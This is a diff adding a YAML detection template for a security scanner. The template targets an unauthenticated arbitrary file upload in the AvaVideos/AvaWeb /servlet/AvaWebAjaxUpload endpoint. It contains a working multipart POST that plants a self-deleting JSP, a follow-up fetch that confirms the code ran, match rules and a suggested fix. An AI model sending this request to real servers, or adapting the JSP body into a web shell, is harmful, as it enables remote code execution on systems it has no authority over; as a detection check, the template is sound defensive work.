@@ -1,0 +1,82 @@
+Checked: false
+Id: 0
+VulnIde: vuln-conv-avaweb-ajax-upload
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: POST
+    Url: /servlet/AvaWebAjaxUpload
+    Headers: "Content-Type: multipart/form-data; boundary=TssPocAva1"
+    PostData: "--TssPocAva1\r\nContent-Disposition: form-data; name=\"avaWebAjaxFileName\"\r\n\r\n\r\n--TssPocAva1\r\nContent-Disposition: form-data; name=\"sessionId\"\r\n\r\nconv9a1poc.jsp\r\n--TssPocAva1\r\nContent-Disposition: form-data; name=\"avaWebAjaxFile\"; filename=\"conv.png\"\r\nContent-Type: image/png\r\n\r\n<%out.print(\"ts7f3a9c2e8b1d4p6\");new java.io.File(application.getRealPath(request.getServletPath())).delete();%>\r\n--TssPocAva1--\r\n"
+    AdditionalParams: ''
+    Remark: sessionId 决定落盘 jsp 文件名，上传只回显标记并自删除的 JSP
+    ExecuteCondition: ''
+  - Method: GET
+    Url: /conv9a1poc.jsp
+    Headers: ''
+    PostData: ''
+    AdditionalParams: ''
+    Remark: 回取上传文件，验证标记回显（文件已被自删除逻辑清理）
+    ExecuteCondition: ''
+MatchRules:
+  - MatchType: text
+    ResponseIndex: 0
+    Target: body
+    Condition: contains
+    Content: '"success":true'
+    Logic: and
+    SpecialRules: []
+  - MatchType: text
+    ResponseIndex: 1
+    Target: body
+    Condition: contains
+    Content: ts7f3a9c2e8b1d4p6
+    Logic: and
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 80
+Author: TestSecScan
+CweId: CWE-434
+CvssScore: '9.8'
+Fingerprint: AvaVideos
+Lang:
+  - java
+Tags:
+  - upload
+  - rce
+TagStatus: auto
+TagSource: auto
+CvssVector: CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: AvaVideos AvaWebAjaxUpload 任意文件上传（取回验证）
+    Description: |
+      AvaVideos/AvaWeb 视频平台的 /servlet/AvaWebAjaxUpload 接口未鉴权：sessionId 表单字段
+      直接决定落盘的 JSP 文件名，avaWebAjaxFile 文件字段内容原样写入并可被解析执行。
+      判定依据（**双重条件**）：上传响应 JSON 必须含 "success":true，且回取
+      /conv9a1poc.jsp 必须包含探测标记 ts7f3a9c2e8b1d4p6（证明 JSP 被解析执行）；
+      两个条件同时满足才判定，误报率低。
+      已知边界：上传的 JSP 执行一次即自删除；若服务端把文件存到非根路径（uri 不在根），
+      第 2 步取不到则漏报不误报。
+    Solution: |
+      对上传接口增加鉴权与扩展名白名单；sessionId 参与路径拼接处做规范化与限制。
+  en:
+    Name: AvaVideos AvaWebAjaxUpload Arbitrary File Upload (Fetch-back Verify)
+    Description: |
+      The /servlet/AvaWebAjaxUpload endpoint of AvaVideos/AvaWeb is unauthenticated: the
+      sessionId form field directly controls the saved JSP filename, and the
+      avaWebAjaxFile part is written verbatim and executed.
+      Detection (dual condition): the upload response JSON must contain "success":true AND
+      fetching /conv9a1poc.jsp must return the probe marker ts7f3a9c2e8b1d4p6 (proving the
+      JSP executed); both must hold, keeping false positives low.
+      Known limits: the JSP self-deletes after one execution; if the server stores files
+      under a non-root path, step 2 misses (false negative, not false positive).
+    Solution: |
+      Add auth and extension whitelist to the upload endpoint; normalize/limit sessionId
+      path composition.
